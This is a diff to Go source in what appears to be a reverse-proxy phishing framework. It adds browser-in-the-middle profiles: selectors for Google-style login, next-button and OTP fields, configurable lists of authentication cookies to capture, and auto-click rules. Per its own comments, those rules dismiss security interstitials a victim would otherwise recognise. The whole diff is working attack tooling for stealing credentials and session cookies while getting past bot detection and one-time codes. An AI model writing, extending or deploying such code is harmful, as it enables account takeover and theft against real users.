@@ -135,6 +135,12 @@ type Phishlet struct {
 	// victim gets a screencast of headless Chrome talking to the real site, so
 	// bot detection that fingerprints the browser sees a genuine one.
 	Bitm bool
+	// Bitm profile. All optional; empty means the Google-shaped defaults.
+	bitmSelectors   map[string][]string
+	bitmCookieURLs  []string
+	bitmAuthCookies []string
+	bitmAuto        []BitmAuto
+	bitmDoneURL     string
 }
 
 type ConfigParam struct {
@@ -271,6 +277,11 @@ func (p *Phishlet) Clear() {
 	p.customParams = make(map[string]string)
 	p.isTemplate = false
 	p.Bitm = false
+	p.bitmSelectors = map[string][]string{}
+	p.bitmCookieURLs = nil
+	p.bitmAuthCookies = nil
+	p.bitmAuto = nil
+	p.bitmDoneURL = ""
 }
 
 func (p *Phishlet) LoadFromFile(site string, path string, customParams *map[string]string) error {
@@ -291,6 +302,12 @@ func (p *Phishlet) LoadFromFile(site string, path string, customParams *map[stri
 	p.Author = c.GetString("author")
 	p.RedirectUrl = c.GetString("redirect_url")
 	p.Bitm = c.GetBool("bitm")
+	// provider profile for bitm hosts (optional, Google defaults apply otherwise)
+	p.bitmSelectors = parseBitmSelectors(c)
+	p.bitmCookieURLs = cleanStrings(c.GetStringSlice("bitm_cookie_urls"))
+	p.bitmAuthCookies = cleanStrings(c.GetStringSlice("bitm_auth_cookies"))
+	p.bitmAuto = parseBitmAuto(c)
+	p.bitmDoneURL = strings.TrimSpace(c.GetString("bitm_done_url"))
 	p.Version, err = p.parseVersion(c.GetString("min_ver"))
 	if err != nil {
 		return err
@@ -1076,3 +1093,102 @@ func (p *Phishlet) paramVal(s string) string {
 	}
 	return ret
 }
+
+// BitmAuto is one "this page is only friction" rule: when the visible text or
+// the URL matches, click the matched control after Delay ms. It lets the bitm
+// transport skip interstitials ("Stay signed in?", "Let's keep your account
+// secure") that a victim would otherwise have to recognise and click.
+type BitmAuto struct {
+	Text  *regexp.Regexp
+	URL   *regexp.Regexp
+	Click *regexp.Regexp
+	Delay int
+}
+
+func clearStr(s string) string { return strings.TrimSpace(s) }
+
+func cleanStrings(in []string) []string {
+	out := make([]string, 0, len(in))
+	for _, s := range in {
+		if s = strings.TrimSpace(s); s != "" {
+			out = append(out, s)
+		}
+	}
+	return out
+}
+
+// parseBitmSelectors reads the optional bitm_selectors map (user/pass/next/otp)
+// into selector lists. A bare string is accepted as a one-element list.
+func parseBitmSelectors(c *viper.Viper) map[string][]string {
+	out := map[string][]string{}
+	raw, ok := c.Get("bitm_selectors").(map[string]interface{})
+	if !ok {
+		return out
+	}
+	for key := range raw {
+		vals := cleanStrings(c.GetStringSlice("bitm_selectors." + key))
+		if len(vals) > 0 {
+			out[key] = vals
+		}
+	}
+	return out
+}
+
+type bitmAutoCfg struct {
+	Text  string `mapstructure:"text"`
+	URL   string `mapstructure:"url"`
+	Click string `mapstructure:"click"`
+	Delay int    `mapstructure:"delay"`
+}
+
+func parseBitmAuto(c *viper.Viper) []BitmAuto {
+	var raw []bitmAutoCfg
+	if err := c.UnmarshalKey("bitm_auto", &raw); err != nil {
+		return nil
+	}
+	var rules []BitmAuto
+	for _, m := range raw {
+		r := BitmAuto{Delay: 600}
+		if m.Text != "" {
+			if re, err := regexp.Compile("(?i)" + m.Text); err == nil {
+				r.Text = re
+			}
+		}
+		if m.URL != "" {
+			if re, err := regexp.Compile("(?i)" + m.URL); err == nil {
+				r.URL = re
+			}
+		}
+		if m.Click != "" {
+			if re, err := regexp.Compile("(?i)" + m.Click); err == nil {
+				r.Click = re
+			}
+		}
+		if r.Click == nil || (r.Text == nil && r.URL == nil) {
+			continue
+		}
+		if m.Delay >= 0 {
+			r.Delay = m.Delay
+		}
+		rules = append(rules, r)
+	}
+	return rules
+}
+
+// BitmSelectors returns the selector list for a step, falling back to the
+// Google-shaped defaults.
+func (p *Phishlet) BitmSelectors(step string) []string {
+	if p != nil && len(p.bitmSelectors[step]) > 0 {
+		return p.bitmSelectors[step]
+	}
+	switch step {
+	case "user":
+		return []string{"#identifierId", "input[type=email]"}
+	case "next":
+		return []string{"#identifierNext", "#passwordNext"}
+	case "otp":
+		return []string{"input[name=otp]", "input[type=tel][maxlength='6']"}
+	}
+	return nil
+}
+
